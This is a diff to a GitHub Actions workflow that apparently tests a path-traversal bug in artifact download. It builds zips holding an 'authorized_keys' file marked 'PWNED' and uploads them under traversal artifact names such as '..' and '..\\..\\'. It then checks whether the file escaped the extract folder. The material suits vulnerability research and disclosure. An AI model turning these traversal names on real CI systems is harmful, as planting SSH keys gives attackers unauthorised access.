@@ -11,24 +11,31 @@ jobs:
       - name: build crafted zips (clean entry names, traversal goes in artifact NAME)
         run: |
           set -x
-          rm -rf /tmp/sec-name-zips && mkdir -p /tmp/sec-name-zips/a /tmp/sec-name-zips/b
-          echo 'PWNED-via-artifact-NAME v8' > /tmp/sec-name-zips/a/authorized_keys
-          echo 'decoy' > /tmp/sec-name-zips/b/decoy.txt
           python3 - <<'EOF'
-          import zipfile, os
-          os.makedirs('/tmp/sec-name-zips', exist_ok=True)
+          import zipfile
           with zipfile.ZipFile('/tmp/nameA.zip','w') as z:
               z.writestr('authorized_keys', 'PWNED-via-artifact-NAME v8\n')
           with zipfile.ZipFile('/tmp/nameB.zip','w') as z:
               z.writestr('decoy.txt', 'decoy\n')
-          print(zipfile.ZipFile('/tmp/nameA.zip').namelist())
-          print(zipfile.ZipFile('/tmp/nameB.zip').namelist())
           EOF
-      - name: upload artifact with traversal name
+      - name: name variant bare-dotdot (POSIX 1-level escape)
+        continue-on-error: true
         uses: ./.github/actions/upload-crafted
         with:
-          name: ../../../../tmp/sec-name-lab
+          name: ".."
           zip-path: /tmp/nameA.zip
+      - name: name variant backslash (Windows escape)
+        continue-on-error: true
+        uses: ./.github/actions/upload-crafted
+        with:
+          name: "..\\..\\sec-name-lab-win"
+          zip-path: /tmp/nameA.zip
+      - name: name variant dots-inside control
+        continue-on-error: true
+        uses: ./.github/actions/upload-crafted
+        with:
+          name: "normal..dots"
+          zip-path: /tmp/nameB.zip
       - name: upload decoy artifact
         uses: ./.github/actions/upload-crafted
         with:
@@ -40,7 +47,6 @@ jobs:
     steps:
       - run: |
           set -x
-          sudo rm -rf /tmp/sec-name-lab 2>/dev/null || rm -rf /tmp/sec-name-lab 2>/dev/null || true
           rm -rf /tmp/sec-name-lab-victim && mkdir -p /tmp/sec-name-lab-victim/extract
       - uses: actions/download-artifact@v8
         with:
@@ -48,25 +54,25 @@ jobs:
       - name: check escape
         run: |
           set -x
-          echo "=== victim extract tree:"
-          find /tmp/sec-name-lab-victim -type f 2>/dev/null
-          echo "=== escape target /tmp/sec-name-lab:"
-          ls -la /tmp/sec-name-lab/ 2>&1 || echo "NOT CREATED"
-          cat /tmp/sec-name-lab/authorized_keys 2>&1 || true
+          echo "=== victim tree (all):"
+          find /tmp/sec-name-lab-victim 2>/dev/null
+          echo "=== authorized_keys escaped to victim root?"
+          cat /tmp/sec-name-lab-victim/authorized_keys 2>&1 || true
+          echo "=== backslash-named dir inside extract?"
+          ls -la /tmp/sec-name-lab-victim/extract/ 2>&1 || true
   download-v4:
     needs: upload-crafted
     runs-on: sec-research
     steps:
       - run: |
           set -x
-          rm -rf /tmp/sec-name-lab4 /tmp/sec-name-lab-victim4 && mkdir -p /tmp/sec-name-lab-victim4/extract
+          rm -rf /tmp/sec-name-lab-victim4 && mkdir -p /tmp/sec-name-lab-victim4/extract
       - uses: actions/download-artifact@v4
         with:
           path: /tmp/sec-name-lab-victim4/extract
       - name: check escape v4
         run: |
           set -x
-          echo "=== victim extract tree v4:"
-          find /tmp/sec-name-lab-victim4 -type f 2>/dev/null
-          echo "=== escape target /tmp/sec-name-lab (shared, may exist from v8 job):"
-          ls -la /tmp/sec-name-lab/ 2>&1 || echo "NOT CREATED"
+          echo "=== victim4 tree (all):"
+          find /tmp/sec-name-lab-victim4 2>/dev/null
+          cat /tmp/sec-name-lab-victim4/authorized_keys 2>&1 || true
